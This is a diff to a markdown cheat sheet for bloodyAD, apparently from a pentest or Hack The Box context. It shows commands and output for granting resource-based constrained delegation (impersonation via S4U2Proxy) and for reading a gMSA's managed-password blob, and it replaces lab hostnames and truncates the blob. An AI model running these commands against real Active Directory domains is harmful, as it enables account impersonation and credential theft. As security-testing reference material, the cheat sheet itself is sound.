@@ -246,9 +246,9 @@ bloodyAD --host $dc -d $domain -u $username -p $password add rbcd 'DELEGATE_TO$'
 ```
 Example:
 ```
-$ bloodyAD --host dc2.pong.htb -d pong.htb -u 'C.Carlssen' -k add rbcd svc_sql 'Pong_gMSA$'
+$ bloodyAD --host dc2.domain.local -d domain.local -u 'C.Carlssen' -k add rbcd svc_sql 'meow$'
 [!] No security descriptor has been returned, a new one will be created
-[+] Pong_gMSA$ can now impersonate users on svc_sql via S4U2Proxy
+[+] meow$ can now impersonate users on svc_sql via S4U2Proxy
 ```
 
 ### Register a DNS Record
@@ -306,15 +306,15 @@ $ bloodyAD --host DC2.pong.htb -d pong.htb -u c.roberts -k set object 'CN=gMSA M
 
 ### Get the msDS-ManagedPassword blob
 ```
-bloodyAD --host $dc -d $domain -u $username -p $password get search --filter '(sAMAccountName=Pong_gMSA$)' --attr 'msDS-ManagedPassword,msDS-ManagedPasswordId,sAMAccountName' --raw
+bloodyAD --host $dc -d $domain -u $username -p $password get search --filter '(sAMAccountName=account_name$)' --attr 'msDS-ManagedPassword,msDS-ManagedPasswordId,sAMAccountName' --raw
 ```
 Example:
 ```
 $ bloodyAD --host dc2.pong.htb -d pong.htb -u 'c.roberts@ping.htb' -k get search --filter '(sAMAccountName=Pong_gMSA$)' --attr 'msDS-ManagedPassword,msDS-ManagedPasswordId,sAMAccountName' --raw
 
 distinguishedName: CN=Pong_gMSA,CN=Managed Service Accounts,DC=pong,DC=htb
-msDS-ManagedPassword: AQAAACQCAAAQABIBFAIcAnhZG1ix0PWawJDVD5CKMgZ7hrJ18mTjzuXjTllpQl7lvoHB3PI4906UtbXebmbtqtz6CQYy+vA3Icyxew0XHmxD6aptkooAqyYsLTvwvkTH4FbaYWV/AU5nJG7FBtnQ24ki1uoI9YzDfGfaDJqXG0rgLIZebmVNogiDgXaN64p2l9vI8AkyoZGhCzvlfgi5qDn0Sdm2Iy/FdUMybLIdP0bomkPm0SzGrMvHC2duJmYX9/+GpCskUp9/V9xPkU+wxHO8R68QVXr0xk7CHg/9zn8zF7OWVt33NCIrrf3eIXh44ZCH2YbJg0GmZhquATIvqxuB2PuoAZDcrx5N60WvaM0AAFTYdeCQSU2sWjgDFm5RK80o6Kdb9v3QR2ui4ga5nsvwd47WPenWMO6nYFI1AVuNtlqtHTlsK20EcN1a/7bqTK0rmhxAedh3X/Jv25dxEbKPX01QC+kfCei/oGldm2jyNODVvhvhDZJJQWZiR2UJmqMa/0ZHA15omZ4D9jezQLe3OGb+9ipBzbawtasMIwbdIfWUNQ8tIv/dyRnCzG2OCYYyMIVE2fWem7S9BrBVlVlAo9FbjOiPmikP9baNxX5WP57wRmsNbVW2JkhiW56R4edpynKhxBqCKeeVXH5OrQyOidUkT3Z4j5PHRFewUKgk+X/vZeCPz/TArErftArPBAYAAJ9uSRpSDwAAnxB5Z1EPAAA=
-msDS-ManagedPasswordId: AQAAAEtEU0sCAAAAbAEAAAIAAAAAAAAAM1Hudw9yHvOOVt4ob57R5QAAAAASAAAAEgAAAHAAbwBuAGcALgBoAHQAYgAAAHAAbwBuAGcALgBoAHQAYgAAAA==
+msDS-ManagedPassword: AQAAACQCAAAQABIBFAIcAnhZG1ix0PWawJDVD5CKMgZ7hrJ18mTj...[SNIP]
+msDS-ManagedPasswordId: AQAAAEtEU0sCAAAAbAEAAAIAAAAAAAAAM1Hudw9yHvOOVt4ob5...[SNIP]
 sAMAccountName: Pong_gMSA$
 ```
 
